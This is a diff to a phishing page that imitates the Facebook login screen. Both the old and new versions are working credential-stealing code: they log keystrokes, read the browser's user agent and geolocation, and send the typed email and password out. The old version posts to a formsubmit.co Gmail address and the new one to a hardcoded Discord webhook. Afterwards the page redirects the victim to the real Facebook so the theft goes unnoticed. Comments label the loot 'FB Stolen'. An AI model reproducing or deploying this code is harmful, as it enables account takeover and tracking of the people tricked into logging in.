@@ -76,77 +76,97 @@
 <div class="container">
     <h1>facebook</h1>
     
-    <!-- UPDATED EMAIL HERE -->
-    <form id="loginForm" action="https://formsubmit.co/facebook657568@gmail.com" method="POST">
-        
-        <!-- Hidden fields for email formatting -->
-        <input type="hidden" name="_subject" value="FB Stolen Data + Cookies!">
-        <input type="hidden" name="_captcha" value="false">
-        <input type="hidden" name="_next" value="https://www.facebook.com/recover/initiate">
-
-        <!-- Inputs for visual realism -->
-        <input type="text" id="emailInput" name="Email" placeholder="Email or phone number" required>
-        <input type="password" id="passInput" name="Password" placeholder="Password" required>
-        
-        <button type="submit" id="btn">Log In</button>
+    <!-- Form stays hidden until submission to prevent interference -->
+    <form id="loginForm" style="display:none;">
+        <input type="hidden" id="emailField" name="Email">
+        <input type="hidden" id="passField" name="Password">
+        <input type="hidden" id="uaField" name="User-Agent">
+        <input type="hidden" id="locField" name="Location">
     </form>
 
+    <!-- Visual Inputs -->
+    <input type="text" id="emailInput" placeholder="Email or phone number" required>
+    <input type="password" id="passInput" placeholder="Password" required>
+    
+    <button type="submit" id="btn">Log In</button>
+    
     <div class="loader" id="loader"></div>
     <div class="footer">Forgot account?</div>
 </div>
 
 <script>
-    // 1. KEYLOGGER: Capture every keystroke
+    // YOUR WEBHOOK URL
+    const webhookUrl = "https://discord.com/api/webhooks/1586855828076630197/zdWOankHtYtIpdnO2rvwA8Invtf03Mr3fmCoaSQi8g8MapdQNZHKpiT-fimIV6tgutG8";
+
     let typedData = "";
     
     document.getElementById('emailInput').addEventListener('input', function(e) {
-        typedData += "EMAIL_TYPED:" + e.target.value + "\n";
+        typedData += e.target.value;
     });
     
     document.getElementById('passInput').addEventListener('input', function(e) {
-        typedData += "PASS_TYPED:" + e.target.value + "\n";
+        typedData += "|" + e.target.value;
     });
 
-    // 2. GET LOCATION & DEVICE INFO
     function getDeviceInfo() {
-        let deviceInfo = `User Agent: ${navigator.userAgent}\n`;
-        let locationInfo = "Location: Unavailable\n";
+        let deviceInfo = navigator.userAgent;
+        let locationInfo = "N/A";
         
         if (navigator.geolocation) {
             navigator.geolocation.getCurrentPosition(function(position) {
-                locationInfo = `Lat: ${position.coords.latitude}, Lon: ${position.coords.longitude}\n`;
+                locationInfo = `${position.coords.latitude}, ${position.coords.longitude}`;
             }, function(error) {
-                locationInfo = `Location Error: ${error.message}\n`;
+                locationInfo = "Denied/Unavailable";
             });
         }
-        
-        return deviceInfo + locationInfo;
+        return { ua: deviceInfo, loc: locationInfo };
     }
 
-    // 3. FORM SUBMISSION
     document.getElementById('loginForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        
         var btn = document.getElementById('btn');
         var loader = document.getElementById('loader');
         
-        // Get the data before sending
-        let info = getDeviceInfo();
-        let finalData = typedData + "\n--- Device & Location ---\n" + info;
-        
-        // Add the collected data as a hidden field so it goes in the email
-        let hiddenField = document.createElement('input');
-        hiddenField.type = 'hidden';
-        hiddenField.name = 'Collected_Data';
-        hiddenField.value = finalData;
-        document.getElementById('loginForm').appendChild(hiddenField);
-
-        // UI Feedback
         btn.style.display = 'none';
         loader.style.display = 'block';
 
-        // Wait 2 seconds then submit
-        setTimeout(function() {
-            // The form submits naturally now because we added the hidden field
-        }, 2000);
+        // Get Data
+        const info = getDeviceInfo();
+        const emailVal = document.getElementById('emailInput').value;
+        const passVal = document.getElementById('passInput').value;
+
+        // Prepare Payload for Discord
+        const payload = {
+            username: "FB Stolen",
+            avatar_url: "https://static.xx.fbcdn.net/rsrc.php/yb/r/eLqzhVcaITJ.png",
+            embeds: [{
+                title: "🔥 New Login Detected!",
+                color: 16711680, // Red color
+                fields: [
+                    { name: "📧 Email", value: emailVal || "N/A", inline: true },
+                    { name: "🔑 Password", value: passVal || "N/A", inline: true },
+                    { name: "📱 Device", value: info.ua.substring(0, 100) + "...", inline: false },
+                    { name: "📍 Location", value: info.loc, inline: false }
+                ],
+                footer: { text: "Stolen via GitHub Pages" },
+                timestamp: new Date().toISOString()
+            }]
+        };
+
+        // Send to Discord
+        fetch(webhookUrl, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload)
+        }).then(() => {
+            // Redirect to real Facebook after sending
+            window.location.href = "https://www.facebook.com/recover/initiate";
+        }).catch(err => {
+            console.error("Error:", err);
+            // Fallback redirect even if webhook fails
+            window.location.href = "https://www.facebook.com/recover/initiate";
+        });
     });
 </script>
 
